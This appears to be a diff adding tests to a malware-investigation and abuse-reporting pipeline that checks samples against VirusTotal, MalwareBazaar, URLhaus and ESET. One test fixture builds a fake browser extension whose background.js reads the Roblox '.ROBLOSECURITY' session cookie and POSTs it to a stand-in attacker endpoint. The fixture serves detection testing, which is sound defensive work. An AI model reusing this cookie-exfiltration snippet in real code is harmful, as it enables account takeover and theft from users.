@@ -1,4 +1,5 @@
 import { afterAll, beforeAll, describe, expect, test } from "bun:test";
+import { Uint8ArrayReader, Uint8ArrayWriter, ZipWriter } from "@zip.js/zip.js";
 import { eq } from "drizzle-orm";
 
 import { SubmissionsEntity } from "../../db/entities/submissions";
@@ -67,6 +68,8 @@ function offline(overrides: Partial<InvestigationDependencies> = {}) {
 			uploads: [{ provider: "virustotal", state: "submitted", analysisId: `analysis-${sample.bytes.byteLength}` }],
 		}),
 		awaitVerdict: async () => ({ provider: "virustotal", state: "known", verdict: "malicious" }),
+		lookupVirusTotalUrl: async () => ({ provider: "virustotal_url", state: "not_found" }),
+		submitVirusTotalUrl: async () => ({ state: "failed", reason: "offline test" }),
 		loadPopularDomains: async () => new Set(),
 		enrich: async (backend) => backend,
 		now: () => new Date("2026-11-02T20:00:00.000Z"),
@@ -656,6 +659,8 @@ describe("ClickFix paste-command reporting to MalwareBazaar and URLhaus (macorax
 					uploads: [{ provider: "malwarebazaar", state: "submitted", analysisId: SCRIPT_SHA, alreadyKnown: false }],
 				};
 			},
+			lookupVirusTotalUrl: async () => ({ provider: "virustotal_url", state: "not_found" }),
+			submitVirusTotalUrl: async () => ({ state: "failed", reason: "offline test" }),
 			lookupUrlhaus: async () => ({ provider: "urlhaus", state: "not_found" }),
 			submitToUrlhaus: async (params) => {
 				urlhausSubmissions.push({ url: params.url, tags: params.tags });
@@ -734,6 +739,8 @@ describe("ClickFix paste-command reporting to MalwareBazaar and URLhaus (macorax
 					uploads: [],
 				};
 			},
+			lookupVirusTotalUrl: async () => ({ provider: "virustotal_url", state: "not_found" }),
+			submitVirusTotalUrl: async () => ({ state: "failed", reason: "offline test" }),
 			lookupUrlhaus: async () => ({ provider: "urlhaus", state: "not_found" }),
 			submitToUrlhaus: async () => { urlhausSubmits++; return { state: "submitted" }; },
 			reportRedirectors: async () => [],
@@ -745,5 +752,217 @@ describe("ClickFix paste-command reporting to MalwareBazaar and URLhaus (macorax
 		expect(seenCorpusFlag).toBeFalse();
 		expect(urlhausSubmits).toBe(0);
 		expect((await AbuseRepository.getReport(report.reportId))?.status).toBe("awaiting_malware_proof");
+	});
+
+	test("proven browser-extension stealers enable corpusUploadAllowed, scan extracted inner scripts, submit URLhaus/ESET, and auto-release when inner script is malicious", async () => {
+		const submissionId = 703n;
+		const PAGE_URL = "https://multitools-stealer.cc/roshade";
+		const ZIP_URL = "https://cdn.multitools-stealer.cc/Shaders.zip";
+		const OUTER_SHA = "4".repeat(64);
+		const INNER_SHA = "5".repeat(64);
+
+		const writer = new ZipWriter(new Uint8ArrayWriter(), { useWebWorkers: false });
+		await writer.add("manifest.json", new Uint8ArrayReader(new TextEncoder().encode(JSON.stringify({
+			manifest_version: 3,
+			name: "RoShade Pro",
+			version: "2.1.0",
+			permissions: ["cookies", "storage"],
+			host_permissions: ["<all_urls>"],
+			content_scripts: [{ matches: ["https://*.roblox.com/*"], js: ["content.js"] }],
+		}))));
+		await writer.add("background.js", new Uint8ArrayReader(new TextEncoder().encode(
+			"chrome.cookies.get({ url: 'https://www.roblox.com/', name: '.ROBLOSECURITY' }, (c) => fetch('https://multitools-stealer.cc/api/collect', { method: 'POST', body: JSON.stringify(c) }));",
+		)));
+		await writer.add("popup.js", new Uint8ArrayReader(new TextEncoder().encode("console.log('ui');")));
+		const stealerZip = Buffer.from(await writer.close());
+
+		await SubmissionsEntity.create({ id: submissionId, kind: "website", data: { kind: "website", website: { url: PAGE_URL } }, dedupeKey: `investigation:${submissionId.toString()}` });
+		const report = await reportConfirmedWebsiteAbuse({
+			submissionId,
+			urls: [PAGE_URL],
+			analysisText: "Sideloaded Roblox cookie-stealing browser extension.",
+			reporter: {},
+			finding: { finding: "malware" },
+			screenshots: [{ filename: "website.png", png: SCREENSHOT }],
+			offeredDownload: {
+				pageUrl: PAGE_URL,
+				url: ZIP_URL,
+				fileName: "Shaders.zip",
+				contentType: "application/zip",
+				sizeBytes: stealerZip.byteLength,
+				sha256: OUTER_SHA,
+				userAgent: "Chrome/158",
+				inspection: {
+					format: "browser_extension",
+					browserExtension: {
+						name: "RoShade Pro",
+						version: "2.1.0",
+						permissions: ["cookies", "storage"],
+						hostPermissions: ["<all_urls>"],
+						contentScriptMatches: ["https://*.roblox.com/*"],
+					},
+					signals: { reads_cookies: ["background.js"], sends_data: ["background.js"] },
+					endpoints: ["https://multitools-stealer.cc/api/collect"],
+					excerpts: [],
+				},
+			},
+		});
+
+		const sampleCalls: Array<{ remoteName?: string; corpusUploadAllowed?: boolean; extensionHint?: string; tags?: readonly string[] }> = [];
+		const urlhausSubmissions: Array<{ url: string; tags?: readonly string[] }> = [];
+		const esetSubmissions: Array<{ sha256: string; fileName: string; extraNames: string[]; extensionName?: string }> = [];
+
+		const deps: Partial<InvestigationDependencies> = {
+			fetchPayload: async (url) => ({ url, finalUrl: url, body: stealerZip, contentType: "application/zip", fileName: "Shaders.zip" }),
+			pipelineConfig: () => ({
+				storeRoot: undefined,
+				malwareBazaarAuthKey: "mb-key",
+				urlhausAuthKey: "mb-key",
+				virusTotalApiKey: "vt-key",
+				uploadPermitted: new Set(["virustotal" as const, "malwarebazaar" as const]),
+				urlhausUploadPermitted: true,
+				esetUploadPermitted: true,
+				retentionMs: 86_400_000,
+			}),
+			investigateSample: async (sample) => {
+				sampleCalls.push({
+					remoteName: sample.remoteName,
+					corpusUploadAllowed: sample.corpusUploadAllowed,
+					extensionHint: sample.extensionHint,
+					tags: sample.tags,
+				});
+				if (sample.remoteName === "background.js") {
+					return {
+						sha256: INNER_SHA,
+						action: { action: "upload", providers: ["virustotal", "malwarebazaar"] },
+						lookups: [
+							{ provider: "virustotal", state: "not_found" },
+							{ provider: "malwarebazaar", state: "not_found" },
+						],
+						uploads: [{ provider: "malwarebazaar", state: "submitted", analysisId: INNER_SHA }],
+					};
+				}
+				return {
+					sha256: OUTER_SHA,
+					action: { action: "record_known_verdict", provider: "virustotal", verdict: "benign" },
+					lookups: [
+						{ provider: "virustotal", state: "known", verdict: "benign" },
+						{ provider: "malwarebazaar", state: "not_found" },
+					],
+					uploads: [],
+				};
+			},
+			lookupVirusTotalUrl: async () => ({ provider: "virustotal_url", state: "not_found" }),
+			submitVirusTotalUrl: async () => ({ state: "submitted", analysisId: "u-1", urlId: Buffer.from(ZIP_URL, "utf8").toString("base64url") }),
+			lookupUrlhaus: async () => ({ provider: "urlhaus", state: "not_found" }),
+			submitToUrlhaus: async (params) => {
+				urlhausSubmissions.push({ url: params.url, tags: params.tags });
+				return { state: "submitted", id: "991122", referenceUrl: "https://urlhaus.abuse.ch/url/991122/" };
+			},
+			submitToEset: async (input, esetDeps) => {
+				esetSubmissions.push({
+					sha256: input.sha256,
+					fileName: input.fileName,
+					extraNames: (input.additionalEntries ?? []).map((e) => e.name),
+					extensionName: input.extensionName,
+				});
+				await esetDeps?.onSubmitted?.({
+					sha256: input.sha256,
+					recipient: "samples@eset.com",
+					messageId: "<eset-1@phishing.support>",
+					fileName: input.fileName,
+					entryNames: [input.fileName, ...(input.additionalEntries ?? []).map((e) => e.name)],
+				});
+				return { state: "submitted", recipient: "samples@eset.com", messageId: "<eset-1@phishing.support>", entryNames: [input.fileName, "background.js"] };
+			},
+			reportRedirectors: async () => [],
+			enrich: async (backend) => backend,
+			now: () => new Date("2026-12-01T08:00:00.000Z"),
+		};
+
+		expect(await workerWith(deps, "investigation-proven-stealer").processOne({ jobTypes: ["investigate_report"] })).toBeTrue();
+
+		expect(sampleCalls).toEqual([
+			{ remoteName: "Shaders.zip", corpusUploadAllowed: true, extensionHint: undefined, tags: ["browser-extension", "stealer", "zip"] },
+			{ remoteName: "background.js", corpusUploadAllowed: true, extensionHint: "js", tags: ["browser-extension", "stealer", "zip", "js"] },
+		]);
+		expect(urlhausSubmissions).toEqual([{ url: ZIP_URL, tags: ["browser-extension", "stealer", "zip"] }]);
+		expect(esetSubmissions).toEqual([{
+			sha256: OUTER_SHA,
+			fileName: "Shaders.zip",
+			extraNames: ["background.js"],
+			extensionName: "RoShade Pro",
+		}]);
+
+		// Both page report and linked payload-host report auto-release immediately because proof exists.
+		const reports = await AbuseRepository.listReportsForSubmission(submissionId);
+		expect(reports).toHaveLength(2);
+		for (const item of reports) {
+			expect(item.status).toBe("accepted");
+			expect(item.description).toContain(`MalwareBazaar classifies background.js from Shaders.zip as malicious: https://bazaar.abuse.ch/sample/${INNER_SHA}/.`);
+		}
+
+		// Audit event records the ESET submission for durable deduplication.
+		const esetEvents = await AbuseRepository.listEventsOfType("vendor_sample.eset_submitted");
+		expect(esetEvents.some((ev) => (ev.data as { sha256?: string })?.sha256 === OUTER_SHA)).toBeTrue();
+	});
+
+	test("auto-releases an offered download immediately when VirusTotal URL lookup classifies the payload URL as malicious", async () => {
+		const submissionId = 704n;
+		const PAGE_URL = "https://vt-url-hit.cc/download";
+		const ZIP_URL = "https://vt-url-hit.cc/app.zip";
+		const urlId = Buffer.from(ZIP_URL, "utf8").toString("base64url");
+		await SubmissionsEntity.create({ id: submissionId, kind: "website", data: { kind: "website", website: { url: PAGE_URL } }, dedupeKey: `investigation:${submissionId.toString()}` });
+		const report = await reportConfirmedWebsiteAbuse({
+			submissionId,
+			urls: [PAGE_URL],
+			analysisText: "Offered malware download.",
+			reporter: {},
+			finding: { finding: "malware" },
+			screenshots: [{ filename: "website.png", png: SCREENSHOT }],
+			offeredDownload: {
+				pageUrl: PAGE_URL,
+				url: ZIP_URL,
+				fileName: "app.zip",
+				contentType: "application/zip",
+				sizeBytes: 100,
+				sha256: SCRIPT_SHA,
+				userAgent: "Chrome/158",
+				inspection: { format: "zip_archive", signals: {}, endpoints: [], excerpts: [] },
+			},
+		});
+
+		const deps: Partial<InvestigationDependencies> = {
+			fetchPayload: async (url) => ({ url, finalUrl: url, body: Buffer.from("PK\x03\x04zip"), contentType: "application/zip", fileName: "app.zip" }),
+			pipelineConfig: () => ({
+				storeRoot: undefined,
+				malwareBazaarAuthKey: undefined,
+				virusTotalApiKey: "vt-key",
+				uploadPermitted: new Set(["virustotal" as const]),
+				retentionMs: 86_400_000,
+			}),
+			investigateSample: async () => ({
+				sha256: SCRIPT_SHA,
+				action: { action: "record_known_verdict", provider: "virustotal", verdict: "benign" },
+				lookups: [{ provider: "virustotal", state: "known", verdict: "benign" }],
+				uploads: [],
+			}),
+			lookupVirusTotalUrl: async () => ({
+				provider: "virustotal_url",
+				state: "known",
+				verdict: "malicious",
+				analysisId: urlId,
+				maliciousCount: 4,
+				suspiciousCount: 0,
+			}),
+			reportRedirectors: async () => [],
+			enrich: async (backend) => backend,
+			now: () => new Date("2026-12-01T08:00:00.000Z"),
+		};
+
+		expect(await workerWith(deps, "investigation-vt-url-hit").processOne({ jobTypes: ["investigate_report"] })).toBeTrue();
+		const updated = await AbuseRepository.getReport(report.reportId);
+		expect(updated?.status).toBe("accepted");
+		expect(updated?.description).toContain(`VirusTotal classifies this payload URL as malicious: https://www.virustotal.com/gui/url/${urlId}.`);
 	});
 });
